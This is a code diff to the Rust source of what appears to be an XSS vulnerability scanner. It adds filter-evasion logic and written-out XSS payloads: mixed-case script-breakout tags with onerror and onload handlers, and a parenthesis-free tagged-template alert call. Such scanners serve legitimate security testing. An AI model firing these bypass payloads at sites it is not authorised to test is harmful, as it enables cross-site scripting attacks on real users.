@@ -104,6 +104,14 @@ pub(crate) fn prune_blocked_raw_angles(
         .collect()
 }
 
+/// Payloads that carry raw angles although the filter seems to block them.
+fn angle_filter_bypass(p: &str) -> bool {
+    use crate::payload::synthesis;
+    synthesis::is_positional_pad_bypass(p)
+        || synthesis::is_sub_filter_doubled_bypass(p)
+        || synthesis::is_tag_filter_bypass(p)
+}
+
 /// Whether [`prune_blocked_raw_angles`] drops `p` for these invalid specials.
 pub(crate) fn raw_angle_pruned(p: &str, invalid_specials: &[char]) -> bool {
     let block_lt = invalid_specials.contains(&'<');
@@ -117,9 +125,8 @@ pub(crate) fn raw_angle_pruned(p: &str, invalid_specials: &[char]) -> bool {
     // Doubled-angle ("sub-not-gsub") bypasses carry raw `<`/`>` for the
     // same reason — the second angle opens a tag once a one-shot filter
     // has consumed the first. See `synthesis::sub_filter_doubled_payloads`.
-    !(crate::payload::synthesis::is_positional_pad_bypass(p)
-        || crate::payload::synthesis::is_sub_filter_doubled_bypass(p))
-        && ((block_lt && p.contains('<')) || (block_gt && p.contains('>')))
+    // Whole-tag filters are the third case (`synthesis::tag_filter_payloads`).
+    !angle_filter_bypass(p) && ((block_lt && p.contains('<')) || (block_gt && p.contains('>')))
 }
 /// Common encoded forms of `<` / `>` we look for when deciding whether a
 /// payload depends on angle brackets. A payload that carries any of these
@@ -181,9 +188,9 @@ pub(crate) fn hoist_angle_free_payloads(
         return payloads;
     }
     // Three tiers, front to back:
-    //   pad   — leading-window ("positional") and doubled-angle ("sub-not-gsub")
-    //           bypass payloads (raw `<` on purpose). When angles are reported
-    //           blocked the block may be positional or one-shot, and these are
+    //   pad   — leading-window ("positional"), doubled-angle ("sub-not-gsub") and
+    //           whole-tag filter bypass payloads (raw `<` on purpose). When angles
+    //           are reported blocked the block may be one of those, and these are
     //           then the *only* shapes that can reach a tag injection, so they
     //           must lead — otherwise the DOM phase's inert-echo early exit can
     //           retire before they are ever tried.
@@ -193,9 +200,7 @@ pub(crate) fn hoist_angle_free_payloads(
     let mut clean: Vec<String> = Vec::with_capacity(payloads.len());
     let mut rest: Vec<String> = Vec::with_capacity(payloads.len());
     for p in payloads {
-        if crate::payload::synthesis::is_positional_pad_bypass(&p)
-            || crate::payload::synthesis::is_sub_filter_doubled_bypass(&p)
-        {
+        if angle_filter_bypass(&p) {
             pad.push(p);
         } else if payload_is_angle_free(&p) {
             clean.push(p);
@@ -257,9 +262,9 @@ pub(crate) fn get_js_breakout_payloads() -> Vec<String> {
     let id_marker = crate::scanning::markers::id_marker();
 
     let base_templates = [
-        format!("</script><img src=x onerror={{JS}} class={}>", class_marker),
-        format!("</script><svg onload={{JS}} class={}>", class_marker),
-        format!("</script><img src=x onerror={{JS}} id={}>", id_marker),
+        format!("</scRipt><img src=x onerror={{JS}} class={}>", class_marker),
+        format!("</scRipt><svg onload={{JS}} class={}>", class_marker),
+        format!("</scRipt><img src=x onerror={{JS}} id={}>", id_marker),
     ];
 
     let breakout_prefixes: &[&str] = &["", "';", "\";", "*/"];
@@ -344,12 +349,18 @@ fn js_string_needs_tag_breakout(
 /// scannable for). On an HTML body these parse-fail as whole-document
 /// JavaScript, so they add no false positives — only the DOM phase's
 /// content-type-aware JS-context check upgrades them to V.
-pub(crate) fn get_jsonp_callback_payloads() -> Vec<String> {
-    vec![
+///
+/// `parens_blocked` adds the tagged-template call, which needs none.
+pub(crate) fn get_jsonp_callback_payloads(parens_blocked: bool) -> Vec<String> {
+    let mut out = vec![
         "alert(document.domain)//".to_string(),
         ";alert(1)//".to_string(),
         "-alert(1)-".to_string(),
-    ]
+    ];
+    if parens_blocked {
+        out.push("alert`1`//".to_string());
+    }
+    out
 }
 /// Round-robin interleave several payload families into one list so that any
 /// prefix samples *every* family proportionally (issue #1156). Used for the
@@ -408,7 +419,11 @@ pub(crate) fn get_dom_payloads(
     // window; on an HTML body they parse-fail as whole-document JS and add no
     // findings. Skipped only when the user restricts to custom payloads.
     if !args.only_custom_payload {
-        payloads.splice(0..0, get_jsonp_callback_payloads());
+        let parens_blocked = param
+            .invalid_specials
+            .as_ref()
+            .is_some_and(|c| c.contains(&'(') || c.contains(&')'));
+        payloads.splice(0..0, get_jsonp_callback_payloads(parens_blocked));
     }
     Ok(crate::scanning::xss_common::apply_custom_alert_substitution(payloads, args))
 }
